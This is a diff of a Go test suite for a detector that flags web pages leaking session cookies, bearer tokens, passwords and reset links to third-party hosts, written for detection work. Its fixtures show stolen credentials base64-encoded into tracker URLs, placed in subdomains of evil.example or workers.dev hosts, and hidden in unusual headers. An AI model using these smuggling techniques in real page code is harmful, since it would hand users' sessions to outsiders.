@@ -219,10 +219,12 @@ func in64(s string) string { return base64.StdEncoding.EncodeToString([]byte(s))
 func TestLeaksOfWhatAPageUses(test *testing.T) {
 	t := leaksIn(test)
 	raw, token := t.hidden("s:"+randAlnum(test, 24)+".7"+randAlnum(test, 20)+"+x/"), t.secret(42)
+	small := t.hidden("7a" + strings.ToLower(randAlnum(test, 38)))
 	cookie := url.QueryEscape(raw)
 	learnt := []string{
 		"GET https://shop.test/" + opened + "\n< Set-Cookie: connect.sid=" + cookie + "; Path=/; HttpOnly",
 		"POST https://api.shop.test/cart\nOrigin: https://www.shop.test\nAuthorization: Bearer " + token,
+		"GET https://api.shop.test/cart\nOrigin: https://www.shop.test\nX-Auth-Token: " + small,
 	}
 	for name, c := range map[string]struct{ request, want string }{
 		"in the address":           {getC + "s=" + cookie + fromShop, inCookie + " (address, Medium)"},
@@ -242,9 +244,18 @@ func TestLeaksOfWhatAPageUses(test *testing.T) {
 		"on lines of Windows":      {toC + in64("{\r\n\"t\": \""+token+"\"}"), inToken + " (body, Medium)"},
 		"in a list":                {toC + in64(`["`+token+`"]`), inToken + " (body, Medium)"},
 		"in one on lines":          {toC + in64("[\n \""+token+"\"]"), inToken + " (body, Medium)"},
+		"on its own in base64":     {getC + "c=" + url.QueryEscape(in64(token)) + fromShop, inToken + " (address, Medium)"},
+		"all cookies in base64":    {getC + "c=" + url.QueryEscape(in64("theme=dark; connect.sid="+cookie)) + fromShop, inCookie + " (address, Medium)"},
+		"a form in base64":         {toC + in64("a=1&c="+cookie+"&d=2"), inCookie + " (body, Medium)"},
+		"escaped in base64":        {toC + in64(url.QueryEscape(`{"t":"`+raw+`"}`)), inCookie + " (body, Medium)"},
+		"after other letters":      {toC + in64("Schlüßel t="+token), inToken + " (body, Medium)"}, // one of which is cut by the first 16 characters
+		"after what isn't base64":  {"GET https://t.tracker.example/v1/x-" + strings.TrimRight(in64("t="+token), "=") + "/1.gif" + fromShop, inToken + " (address, Medium)"},
 		"in a list of lists":       {toC + in64(`[["`+token+`"]]`), inToken + " (body, Medium)"},
 		"in a header":              {"GET https://api.maps.example/v1" + fromShop + "\nAuthorization: Bearer " + token, inToken + " (Authorization header, Low)"},
 		"in another header":        {"GET https://api.maps.example/v1" + fromShop + "\nX-Token: " + token, inToken + " (X-Token header, Low)"},
+		"in one for any site":      {"GET https://api.maps.example/v1" + fromShop + "\nAccept-Language: " + token, inToken + " (Accept-Language header, Medium)"},
+		"in the name of the host":  {"GET https://x." + small + ".evil.example/1.gif" + fromShop, inToken + " (host name, Medium)"},
+		"in that of a customer":    {"GET https://" + small + ".workers.dev/1.gif" + fromShop, inToken + " (host name, Medium)"},
 		"for a WebSocket":          {"GET https://live.maps.example/v1" + fromShop + "\nSec-WebSocket-Protocol: chat, " + token, inToken + " (Sec-Websocket-Protocol header, Medium)"},
 		"in a header and the body": {"POST https://api.maps.example/v1" + fromShop + "\nX-Token: " + token + "\n\n" + token, inToken + " (body, Medium)"},
 		"a token and a cookie":     {toC + token + " " + raw, inToken + " (body, Medium)|" + inCookie + " (body, Medium)"},
@@ -270,6 +281,33 @@ func TestLeaksOfWhatAPageUses(test *testing.T) {
 	header := collect(t.d, request(test, "POST https://t.tracker.example/c"+fromShop+"\nAuthorization: Bearer "+token))[inToken]
 	if header.Key == "" || header.Key == f.Key {
 		t.Errorf("both have the key %q", f.Key)
+	}
+	// Nor is what another site's pages send there.
+	t.sees("POST https://api.shop.test/cart\nOrigin: https://news.example\nAuthorization: Bearer " + token)
+	if other := collect(t.d, request(test, strings.ReplaceAll(toC, "shop.test", "news.example")+token))[inToken]; other.Key == "" || other.Key == f.Key {
+		t.Errorf("two pages have the keys %q and %q", other.Key, f.Key)
+	}
+	// Hosts are what findings are counted by, so that they stay apart.
+	hosts := map[string]bool{}
+	for _, host := range []string{"x." + small, "y." + small, "x." + small, "y"} {
+		m := request(test, "GET https://"+host+".evil.example/"+small+fromShop)
+		f = collect(t.d, m)[inToken]
+		if f.Scrub(m.Mask()); !regexp.MustCompile(`^https://(?:[xy]\.redacted-[0-9a-f]{12}|y)\.evil\.example:443$`).MatchString(f.Host) {
+			t.Errorf("host %q", f.Host)
+		}
+		hosts[f.Host] = true
+	}
+	if len(hosts) != 3 {
+		t.Errorf("hosts %v", hosts)
+	}
+
+	// At Amazon, each API of an application has a site's name of its own.
+	api := "GET https://a1b2.execute-api.eu-west-1.amazonaws.com/prod" + fromShop + "\nAuthorization: Bearer " + token
+	if got := t.after(api, strings.Replace(getC, "t.tracker.example/c", "c3d4.execute-api.eu-west-1.amazonaws.com/ws", 1)+"token="+token+fromShop); got != inToken+" (address, Low)" {
+		t.Errorf("two APIs: %q", got)
+	}
+	if got := t.after(api, toC+token); got != inToken+" (body, Medium)" {
+		t.Errorf("an API's token at a tracker: %q", got)
 	}
 }
 
@@ -325,6 +363,19 @@ func TestLeaksKnowsCookies(test *testing.T) {
 			}
 		}
 	}
+	// One that is too long comes in pieces, which are told apart by a number.
+	for _, name := range []string{"next-auth.session-token.0", "__Secure-authjs.session-token.12", ".AspNetCore.CookiesC1"} {
+		for _, learnt := range []string{sets(name), has(name)} {
+			if got := t.after(learnt, toC+value); got != inCookie+" (body, Medium)" {
+				t.Errorf("%q: %q", learnt, got)
+			}
+		}
+	}
+	// WordPress puts the name in front that the user signs in with.
+	wordpress := "jane@shop.test|1766585000|" + value + "|" + t.secret(40)
+	if got := t.after("GET https://shop.test/\nCookie: wordpress_logged_in_0a1b="+url.QueryEscape(wordpress), toC+"c="+url.QueryEscape(wordpress)); got != inCookie+" (body, Medium)" {
+		t.Errorf("a cookie of WordPress: %q", got)
+	}
 	// Others are, too, but a script can have made one that is only seen in a
 	// request, for a purpose of its own.
 	for _, name := range []string{"shop_sid", "myauth", "customer.session", "store-session-id", "remember_me"} {
@@ -358,6 +409,14 @@ func TestLeakBeforeTheTokenIsUsedAtHome(test *testing.T) {
 	home := "GET https://api.shop.test/me" + fromShop + "\nAuthorization: Bearer " + token
 	if got := t.after(away, away); got != "" {
 		t.Errorf("a token for another site: %q", got)
+	}
+	// Which of two others it is for, nobody can say. So it is said of both.
+	partner := strings.Replace(away, "maps", "partner", 1)
+	if got := t.sees(partner); got != inToken+" (Authorization header, Low)" {
+		t.Errorf("a token for two other sites: %q", got)
+	}
+	if f := collect(t.d, request(test, partner))[inToken]; !strings.Contains(f.Description, "the token that it uses at maps.example (Authorization header) to partner.example") || !strings.Contains(f.Description, "If one of the two is not, that one should not have it, whichever was sent it first.") {
+		t.Errorf("description %q", f.Description)
 	}
 	if got := t.sees(home, away); got != inToken+" (Authorization header, Low)" {
 		t.Errorf("after its use at home: %q", got)
@@ -437,6 +496,17 @@ func TestLeaksLeavesOrdinaryTrafficAlone(test *testing.T) {
 			"POST https://cognito-idp.us-east-1.amazonaws.com/" + page + "\n\n" + `{"AccessToken":"` + a + `"}`,
 			"POST https://cognito-idp.us-east-1.amazonaws.com/" + page + "\n\n" + `{"AuthFlow":"REFRESH_TOKEN_AUTH","AuthParameters":{"REFRESH_TOKEN":"` + b + `"}}`,
 		},
+		"Firebase's databases and functions": {
+			"GET https://api.shop.test/me" + page + "\nAuthorization: Bearer " + firebase,
+			"GET https://shop-default-rtdb.firebaseio.com/users/1.json?auth=" + firebase + page,
+			"GET https://shop.firebaseio.com/users/1.json?auth=" + firebase + page,
+			"GET https://shop-default-rtdb.europe-west1.firebasedatabase.app/users/1.json?auth=" + firebase + page,
+			"GET https://us-central1-shop.cloudfunctions.net/orders" + page + "\nAuthorization: Bearer " + firebase,
+		},
+		"AWS AppSync": {
+			"POST https://a1b2.appsync-api.us-east-1.amazonaws.com/graphql" + page + "\nAuthorization: " + cognito,
+			"GET https://a1b2.appsync-realtime-api.us-east-1.amazonaws.com/graphql?payload=e30%3D&header=" + url.QueryEscape(in64(`{"host":"a1b2.appsync-api.us-east-1.amazonaws.com","Authorization":"`+cognito+`"}`)) + page,
+		},
 		"Entra": {
 			"GET https://api.shop.test/me" + page + "\nAuthorization: Bearer " + entra,
 			"GET https://login.microsoftonline.com/common/oauth2/logout?hint=" + entra + page,
@@ -468,11 +538,14 @@ func TestLeaksLeavesOrdinaryTrafficAlone(test *testing.T) {
 		"the page after it": {
 			getC + "dl=" + url.QueryEscape("https://shop.test/thanks?session_id=cs_live_a1b2c3d4e5f6g7h8i9j0k1l2m3n4o5p6q7r8s9") + page,
 			getC + "dl=" + url.QueryEscape("https://shop.test/thanks?token=EC-9AB12345CD678901E&PayerID=ABC123") + page,
+			getC + "dl=" + url.QueryEscape("https://shop.test/thanks?token=5O190127TN364715T&PayerID=QYR5Z8XDVJNXQ") + page,
+			getC + "dl=" + url.QueryEscape("https://shop.test/confirm?status=SUCCESS&orderToken=003."+a+"&checkout_token="+b) + page,
 		},
 		"a password for a service that signs in": {
 			"POST https://tenant.idp.example/co/authenticate" + page + "\n\n" + `{"username":"a","password":"hunter22"}`,
 			"POST https://api.idp.example/v2/token" + page + "\n\ngrant_type=password&username=a&password=hunter22",
 			"POST https://x.supabase.example/auth/v1/signup" + page + "\n\n" + `{"email":"a@b.test","password":"hunter22"}`,
+			"POST https://shop-api.host.example/api/token/" + page + "\n\n" + `{"username":"a","password":"hunter22"}`,
 		},
 		"links to a meeting": {
 			"GET https://zoom.example/j/123456?pwd=" + a + page + opened,
@@ -488,7 +561,9 @@ func TestLeaksLeavesOrdinaryTrafficAlone(test *testing.T) {
 			toC + "url=https://shop.test/a&sid=" + a + "&token=" + b,
 			getC + "dl=https%3A%2F%2Fshop.test%2Freset&sid=" + b + "&token=" + a + page,
 			getC + "dl=https://shop.test/reset&token=" + a + page,
-			getC + "img=https%3A%2F%2Fshop.test%2Fi.png%3Fsig%3D" + a + "%26api_key%3D" + b + "%26csrf_token%3D" + a + page,
+			getC + "img=https%3A%2F%2Fshop.test%2Fi.png%3Fsig%3D" + a + "%26api_key%3D" + b + "%26csrf_token%3D" + a + "%26_token%3D" + b + page,
+			getC + "dl=" + url.QueryEscape("https://shop.test/presets/"+uuid+"?from=https://shop.test/passwords/"+a) + page,
+			getC + "dl=" + url.QueryEscape("https://evilshop.test/reset?token="+a+"&x=https://shop.test.example/reset/"+b) + page,
 			getC + "dl=" + url.QueryEscape("https://shop.test/verify-email/thank-you-for-registering-2026/part-2-of-the-guide") + page,
 			getC + "dl=" + url.QueryEscape("https://shop.test/products/"+a+"?code="+b) + page,
 			getC + "dl=" + url.QueryEscape("https://shop.test/magic-mouse/p/x/"+uuid) + page,
@@ -531,6 +606,7 @@ func TestLeaksOfAPagesAddress(test *testing.T) {
 	once := url.QueryEscape(page)
 	for name, c := range map[string]struct{ request, where string }{
 		"in a parameter":          {"GET https://t.tracker.example/g/collect?v=2&dl=" + once + "&sid=1766585000&dt=Reset" + fromShop, "address"},
+		"in feedback":             {getC + "feedback_url=" + once + fromShop, "address"},
 		"not escaped":             {getC + "token=1&u=https://www.shop.test/?reset_password_token=" + token + "&x=" + randAlnum(test, 20) + fromShop, "address"},
 		"in one within":           {getC + "r=" + url.QueryEscape("https://a.example/?u="+once+"&z=1") + fromShop, "address"},
 		"escaped by escape()":     {getC + "u=" + strings.ReplaceAll(once, "%2F", "/") + "&token=" + randAlnum(test, 20) + fromShop, "address"},
@@ -562,9 +638,14 @@ func TestLeaksOfAPagesAddress(test *testing.T) {
 	for address, risk := range map[string]string{
 		"?token=" + token + "==": "Medium", "?user[access_token]=" + token: "Medium", "?resetToken=" + token: "Medium", "?rt_token=" + token: "Medium", "?mode=resetPassword&oobCode=" + token: "Medium",
 		"?type=recovery&token_hash=" + token: "Medium", "?reset_code=" + token: "Medium", "?__clerk_ticket=" + token: "Medium", "reset?code=" + token: "Medium", "invite/accept?code=" + token: "Medium",
-		"reset/" + token: "Medium", "password/reset/" + token + "?email=a%40b": "Medium", "accounts/reset/MjQ/c5j2k3-" + token + "/": "Medium", "invitations/" + uuid: "Medium", "users/confirm-email/" + token: "Medium",
+		"reset/" + token: "Medium", "password/reset/" + token + "?email=a%40b": "Medium", "accounts/reset/MjQ/c5j2k3-" + token + "/": "Medium", "users/confirm-email/" + token: "Medium",
+		"user/resetPassword/" + token: "Medium", "passwordReset/" + token: "Medium", "account/emailVerification/" + token: "Medium", "password/" + token: "Medium", "invitations/" + token: "Medium",
+		"forgotpassword/" + token: "Medium", "emailverification/" + token: "Medium", "acceptinvite/" + token: "Medium",
+		// These can be the numbers of things
+		"invitations/" + uuid: "Low", "checkout/confirmation/" + uuid: "Low", "verification-requests/" + uuid + "/files": "Low",
 		"accounts/password/reset/key/MjQ-c5j-" + token + "/": "Medium", "app#/reset/" + token + "?x=1": "Medium", "reset/" + token + "#top": "Medium",
 		"?sid=" + token: "Low", "?session_id=" + token: "Low", "?ticket=ST-1-" + token: "Low", "cb?state=1&code=" + token: "Low", "?payment_intent_client_secret=pi_1a_secret_" + token: "Low",
+		"cb?oauth_token=" + token + "&oauth_verifier=1": "Low",
 	} {
 		if got := t.after(getC + "dl=" + url.QueryEscape("https://shop.test/"+address) + fromShop); got != inAddress+" (address, "+risk+")" {
 			t.Errorf("%s: %q, want %s", address, got, risk)
@@ -626,7 +707,7 @@ func TestLeaksOfPasswords(test *testing.T) {
 		}
 		return strings.TrimSpace(b.String())
 	}
-	for _, secret := range []string{"Zq7!", "Zq7!xkWp", `Zq&7"x'kWp`, `Zq\7\"kx\`, "Zq 7+x%41k&=k", "Zqä7ßxké", "/Zq7#x?k&Wp;v", "Zq7!xkWp-and-more-of-it"} {
+	for _, secret := range []string{"Zq7!", "Zq7!xkWp", `Zq&7"x'kWp`, `Zq\7\"kx\`, "Zq 7+x%41k&=k", "Zqä7ßxké", "ZqäkWßxé", "/Zq7#x?k&Wp;v", "Zq7!xkWp-and-more-of-it", `"Zq7"!xkWp`} {
 		t.secrets = []string{secret}
 		form, js := url.QueryEscape(secret), quote(secret)
 		page := "https://shop.test/?a=1&password=" + form + "&b=2"
@@ -646,6 +727,10 @@ func TestLeaksOfPasswords(test *testing.T) {
 			"a field with a list":       `{"password":[` + js + `]}`,
 			"in another order":          `{"value":` + js + `,"password":"[Filtered]","type":"password"}`,
 			"an event":                  `[{"name":"email","value":"a@b"},{"name":"password","value":` + js + `}]`,
+			"with brackets":             `[{"name":"user[email]","value":"a@b"},{"name":"user[password]","value":` + js + `}]`,
+			"and with more of them":     `[{"value":` + js + `,"name":"order[users][0][password]"}]`,
+			"without quotes":            `{password: ` + js + `, remember: true}`,
+			"in GraphQL":                `{"query":` + quote(`mutation { signin(email: "a@b", password: `+js+`) { id } }`) + `}`,
 			"an event, the other way":   `{"a":{"b":1},"c":{"value":` + js + `,"id":"user-password"}}`,
 			"an event with its element": `{"target":{"tag":"input","type":"password"},"value":` + js + `}`,
 			"an event in JSON":          `{"d":` + quote(`{"type":"password","value":`+js+`}`) + `}`,
@@ -683,8 +768,9 @@ func TestLeaksOfPasswordsByAddress(test *testing.T) {
 	for address, risk := range map[string]string{
 		"login.partner.example/": "", "partner.example/api/login": "", "partner.example/users/sign_in": "", "partner.example/v1/accounts:signInWithPassword": "", "partner.example/signUp": "", "partner.example/api/register": "",
 		"partner.example/oauth2/x": "", "auth.partner.example/": "", "partner.example/api/v1/authn": "", "partner.example/idp/idx/identify": "", "sso.partner.example/": "", "partner.example/password/change": "",
-		"partner.example/api/users": "Low", "partner.example/v1/accounts": "Low", "partner.example/graphql": "Low", "partner.example/customers/1": "Low", "partner.example/sessions": "Low", "customer.partner.example/x": "Low",
-		"r.recorder.example/rec/bundle": "Medium", "partner.example/token": "Medium", "partner.example/lessons": "Medium", "partner.example/authors": "Medium", "obsessions.example/": "Medium", "partner.example/catalog/in": "Medium",
+		"partner.example/token": "", "partner.example/api/token/": "", "partner.example/sessions": "", "partner.example/v1/session": "", "partner.example/token/pair": "", "partner.example/session/create": "",
+		"partner.example/api/users": "Low", "partner.example/v1/accounts": "Low", "partner.example/graphql": "Low", "partner.example/customers/1": "Low", "customer.partner.example/x": "Low",
+		"r.recorder.example/rec/bundle": "Medium", "r.recorder.example/sessions/v2/track": "Medium", "r.recorder.example/token/1/event": "Medium", "partner.example/lessons": "Medium", "partner.example/authors": "Medium", "obsessions.example/": "Medium", "partner.example/catalog/in": "Medium",
 		"partner.example/designing": "Medium", "partner.example/blogin": "Medium", "passwort.example/": "Medium", "accountant.example/": "Medium",
 	} {
 		want := ""
@@ -703,6 +789,8 @@ func TestLeaksOfWordsAboutPasswords(test *testing.T) {
 	for _, text := range []string{
 		`{"password":"Your password","pwd":"Passwort","a":{"password":"required","newPassword":"********","password":"[Filtered]","password":"true"},"password_hint":"the usual one","type":"password"}`,
 		`{"password":"•••••••"}`, `{"password":"########"}`, `{"password":"[hidden by us]"}`, `{"password":"{{password1}}"}`, `{"password":"<removed 1>"}`, `{"password":"%PASSWORD1%"}`, `{"password":"***REDACTED1***"}`,
+		`{"errors":{"password":["La contraseña debe tener 8 caracteres"]}}`, `{"errors":{"password":["Das ist zu kurz", "Es fehlt 1 Ziffer"]}}`, `{"labels":{"password":"Hasło","pwd":"Contraseña nueva"}}`,
+		`{"event":"select","pass":"Annual Gold 2026"}`, "event=select&pass=Day+3", `{"password":"Пароль","pwd":"パスワード"}`, `{"password":"CONTRASEÑA"}`, "password=Nouveau+mot+de+passe+sécurisé",
 		`{"errors":{"password":"Must be at least 8 characters"}}`, `{"password":"must contain 1 digit"}`, `{"password":"Please enter 8 or more"}`, `{"password":"The 2 entries don't match"}`, `{"password":"This field is required 1"}`,
 		`{"password":"valid","passwd":"weak","pwd":"Changed"}`, `{"password":"/account/reset-1"}`, `{"password":"https://shop.test/p1"}`, `{"password":"abc"}`, `{"password":""}`, `{"password":null}`, `{"password":true}`,
 		"forgot_password=page1234&reset_password=page1234&showPassword=page1234&has_password=page1234&is-password=page1234&password_reset=page1234", "bypass=page1234&compass=page1234&COMPASS=page1234&passenger=page1234&passport=C01X00T47",
@@ -793,7 +881,33 @@ func TestLeaksMemory(test *testing.T) {
 	if got := t.sees("GET https://t.tracker.example/" + unused + "\nReferer: https://unused.example/"); got != "" {
 		t.Errorf("a cookie that wasn't used for long: %q", got)
 	}
-	// So does a token.
+	// Credentials that nobody was seen to use go first. Any page can make a site
+	// give out many, with images whose addresses that sends on.
+	token := t.secret(40)
+	used := []string{page("quiet.example", "\n< Set-Cookie: my_session="+first), "GET https://api.quiet.example/\nOrigin: https://quiet.example\nAuthorization: Bearer " + token}
+	t.after(used...)
+	var gone, back strings.Builder
+	for i := range 2 * maxOfSite {
+		if i > 0 && i%20 == 0 { // as many as a message is read for
+			t.sees("GET https://www.quiet.example/?" + gone.String() + "\nReferer: https://hostile.example/\nSec-Fetch-Site: cross-site\n< Location: /x?" + gone.String())
+			t.sees("GET https://www.quiet.example/\nReferer: https://hostile.example/\nSec-Fetch-Site: cross-site\n< Location: /x?" + back.String())
+			gone.Reset()
+			back.Reset()
+		}
+		fmt.Fprintf(&gone, "&token=7b%s", randAlnum(test, 30))
+		fmt.Fprintf(&back, "&token=7c%s", randAlnum(test, 30))
+	}
+	given := map[string]int{}
+	for _, c := range t.d.keys.all {
+		given[c.value[:2]]++
+	}
+	if given["7b"] != 0 || given["7c"] != maxOfSite-2 {
+		t.Errorf("credentials that were given out: %v", given)
+	}
+	if got := t.sees("POST https://t.tracker.example/c\nOrigin: https://quiet.example\n\n" + first + " " + token); got != inToken+" (body, Medium)|"+inCookie+" (body, Medium)" {
+		t.Errorf("after many that were given out: %q", got)
+	}
+	// So does a token that is in use.
 	t.d = newLeaks(test)
 	use := "GET https://api.quiet.example/\nOrigin: https://quiet.example\nAuthorization: Bearer " + first
 	t.sees(use)
@@ -842,7 +956,7 @@ func TestLeaksNested(test *testing.T) {
 		// Up to three secrets next to each other
 		inForm, inJSON, inEvents := "a=1", `{"a":"1"`, `[{"a":"1"}`
 		add := func(name, value string) {
-			inForm += "&" + name + "=" + param(value)
+			inForm += "&" + one(name, param(name)) + "=" + param(value)
 			inJSON += "," + quote(name) + ":" + quote(value)
 			if name = quote(name); !strings.HasPrefix(value, "8b") { // which isn't known there
 				inEvents += one(`,{"value":`+quote(value)+`,"type":`+name+`}`, `,{"id":`+name+`,"value":`+quote(value)+`}`)
@@ -858,8 +972,11 @@ func TestLeaksNested(test *testing.T) {
 			add(one("reset_token", "access_token", "oobCode"), address)
 		}
 		if token+address == "" || r.IntN(3) == 0 {
-			password = t.hidden("Zq" + random(5+r.IntN(12), "ab7Zq!\"'\\&=%+ /?#;,{}[]<>.-_~éß*|$@^`"))
-			add(one("password", "newPassword", "user_pwd"), password)
+			// Also with a special character at the beginning. In brackets, it
+			// could be a placeholder.
+			const special = "\"'\\&=%+/?#;,.-_~éß*|$@^`"
+			password = t.hidden(random(r.IntN(2), special) + "Zq" + random(5+r.IntN(12), special+"ab7Zq! {}[]<>"))
+			add(one("password", "newPassword", "user_pwd", "user[password]"), password)
 		}
 		// What they are in, and what that is in
 		s := one(inForm+"&z=2", inJSON+`,"z":2}`, inEvents+"]", "https://www.shop.test/p?"+inForm+"&z=2")
@@ -869,7 +986,7 @@ func TestLeaksNested(test *testing.T) {
 		coded := false // and in base64 only once
 		for range r.IntN(4) {
 			forms := []string{"b=1&d=" + param(s) + "&y=2", "https://www.shop.test/q?b=1&d=" + param(s) + "&y=2", `{"b":"1","d":` + quote(s) + `,"y":2}`, `[{"d":` + quote(s) + `}]`}
-			if !coded && (s[0] == '{' || s[0] == '[' || s[0] == 'h') {
+			if !coded {
 				coding := []*base64.Encoding{base64.StdEncoding, base64.RawStdEncoding, base64.URLEncoding, base64.RawURLEncoding}[r.IntN(4)]
 				forms = append(forms, coding.EncodeToString([]byte(s)))
 			}
@@ -899,13 +1016,13 @@ func fewer(n int) int {
 // A page can make requests that are slow to look at.
 func TestLeaksHostile(t *testing.T) {
 	d := newLeaks(t)
-	// Values that differ from the text only just before their end
+	// Values that are like the text up to where they begin
 	const part = "aB3dE5gH7jK9mN1p"
 	pattern := strings.Repeat(part, maxToken/len(part)-1)
 	for site := range maxKnown / maxOfSite {
 		var set strings.Builder
 		for i := range maxOfSite {
-			fmt.Fprintf(&set, "\n< Set-Cookie: s%d_session=%s%02d%s", i, pattern[:len(pattern)-8*i], site, part[8:])
+			fmt.Fprintf(&set, "\n< Set-Cookie: s%d_session=%02d%s", i, site, pattern[8*i:])
 		}
 		d.Inspect(context.Background(), request(t, fmt.Sprintf("GET https://site%d.example/%s%s", site, opened, set.String())), func(Finding) {})
 	}
@@ -914,6 +1031,10 @@ func TestLeaksHostile(t *testing.T) {
 	}
 	size := fewer(maxScan)
 	fill := func(s string) string { return strings.Repeat(s, size/len(s)) }
+	var tokens strings.Builder
+	for i := uint64(1); tokens.Len() < size; i++ {
+		fmt.Fprintf(&tokens, "&token=7a%016xzq", i*0x9E3779B97F4A7C15)
+	}
 	const known = "a1b2c3d4e5f6a7b8c9d0"
 	// All of them take about a second at most. What this is to catch, work
 	// that grows with the square of the text, takes a minute.
@@ -946,6 +1067,7 @@ func TestLeaksHostile(t *testing.T) {
 		"base64 in one":          fill("eyJhIjoiYSJ9"),
 		"credentials":            fill("https://shop.test/?token=" + known + "&sid=9a8b7c6d5e4f3a2b1c0d "),
 		"a known one":            fill(known + `","`),
+		"many":                   "https://shop.test/?" + tokens.String(),
 	} {
 		t.Run(name, func(t *testing.T) {
 			t.Parallel()
@@ -955,7 +1077,7 @@ func TestLeaksHostile(t *testing.T) {
 				"address": getC + "x=" + url.QueryEscape(text) + fromShop,
 				"path":    "POST https://t.tracker.example/" + url.PathEscape(text) + fromShop + "\n\n" + strings.Repeat("password=hunter22&", 2*maxFields),
 				// A detector knows what redirects lead to
-				"answer": "GET https://t.tracker.example/c" + fromShop + "\n< Location: " + strings.NewReplacer("\r", "", "\n", "").Replace(text),
+				"answer": "GET https://t.tracker.example/c?x=" + url.QueryEscape(text) + fromShop + "\n< Location: " + strings.NewReplacer("\r", "", "\n", "").Replace(text),
 			} {
 				d := newLeaks(t)
 				d.Inspect(context.Background(), request(t, "GET https://api.shop.test/"+fromShop+"\nAuthorization: "+known), func(Finding) {})
@@ -980,16 +1102,33 @@ func TestLeaksHostile(t *testing.T) {
 	})
 }
 
-// There are only so many findings about one request.
-func TestLeaksLimitPerRequest(t *testing.T) {
-	var body strings.Builder
+// There are only so many findings about one request, and those about addresses
+// leave room for others.
+func TestLeaksLimitPerRequest(test *testing.T) {
+	t := leaksIn(test)
+	var addresses, keys strings.Builder
 	for i := range 100 {
-		fmt.Fprintf(&body, "https://shop.test/?a%d_token=%s ", i, randAlnum(t, 30))
+		fmt.Fprintf(&addresses, "https://shop.test/?a%d_token=7a%s ", i, randAlnum(test, 30))
+		fmt.Fprintf(&keys, "\n< Set-Cookie: s%d_session=7a%s", i, randAlnum(test, 30))
+	}
+	token := t.secret(40)
+	use := "GET https://api.shop.test/" + fromShop + "\nAuthorization: Bearer " + token
+	got := t.after(use, toC+addresses.String()+`{"password":"hunter22","t":"`+token+`"}`)
+	if n := strings.Count(got, inAddress); n != maxLeakAddresses || !strings.Contains(got, inToken) || !strings.Contains(got, inFields) {
+		t.Errorf("%d findings about addresses: %s", n, got)
+	}
+	// All kinds together: the names of 50 cookies are told apart
+	page := request(test, "GET https://shop.test/"+opened+keys.String())
+	d := newLeaks(test)
+	d.Inspect(context.Background(), page, func(Finding) {})
+	all := ""
+	for _, c := range d.keys.all {
+		all += c.value + " "
 	}
 	n := 0
-	newLeaks(t).Inspect(context.Background(), request(t, toC+body.String()), func(Finding) { n++ })
-	if n != maxLeaks {
-		t.Errorf("%d findings", n)
+	d.Inspect(context.Background(), request(test, toC+all), func(Finding) { n++ })
+	if len(d.keys.all) != maxLearnt || n != maxLeaks {
+		t.Errorf("%d findings about %d cookies", n, len(d.keys.all))
 	}
 }
 
@@ -998,7 +1137,7 @@ func TestLeaksAtTheSameTime(t *testing.T) {
 	d := newLeaks(t)
 	var all sync.WaitGroup
 	for i := range 8 {
-		token := randAlnum(t, 40)
+		token := "7a" + randAlnum(t, 40)
 		all.Go(func() {
 			for range 50 {
 				for _, text := range []string{"GET https://shop.test/\n< Set-Cookie: session=" + token, toC + token, fmt.Sprintf("GET https://s%d.example/\nCookie: session=%s", i, token)} {
